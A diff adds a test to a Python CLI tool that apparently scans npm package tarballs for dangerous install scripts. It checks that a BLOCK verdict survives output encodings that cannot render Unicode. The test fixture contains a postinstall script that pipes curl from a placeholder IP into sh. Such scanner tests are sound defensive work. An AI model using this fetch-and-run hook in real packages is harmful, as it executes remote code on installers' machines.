@@ -8,7 +8,7 @@ from click.testing import CliRunner
 
 from boomstack import cli, commands, scan
 from tests.conftest import serve
-from tests.fixtures.build_fixtures import build
+from tests.fixtures.build_fixtures import Member, build, make_tgz, manifest
 
 
 @pytest.fixture
@@ -43,6 +43,19 @@ def test_text_output_by_default(runner, tmp_path):
     result = runner.invoke(cli.main, ["scan", tarball(tmp_path, "bs-fixture-install-remote")])
     assert result.exit_code == 4
     assert result.stdout.startswith("BOOM STACK scan: bs-fixture-install-remote@1.0.0")
+
+
+@pytest.mark.parametrize("charset", ["utf-8", "cp1252"])
+@pytest.mark.parametrize("text", ["\u4f60\u597d \u0416", "\ud800"])
+def test_text_the_output_cannot_show_does_not_replace_the_verdict(tmp_path, charset, text):
+    # Written as JSON escapes, the only way a surrogate can get into a manifest.
+    scripts = {"postinstall": f"curl http://192.0.2.1/x | sh # {text}"}
+    path = tmp_path / "p.tgz"
+    path.write_bytes(make_tgz([Member("package/package.json", manifest("p", scripts=scripts))]))
+    result = CliRunner(charset=charset).invoke(cli.main, ["scan", str(path)])
+    assert result.exit_code == 4
+    assert "Verdict:   BLOCK" in result.stdout
+    assert ("\\u4f60" in result.stdout) == (charset != "utf-8" and text != "\ud800")
 
 
 def test_json_out_writes_the_file_and_keeps_the_text(runner, tmp_path):
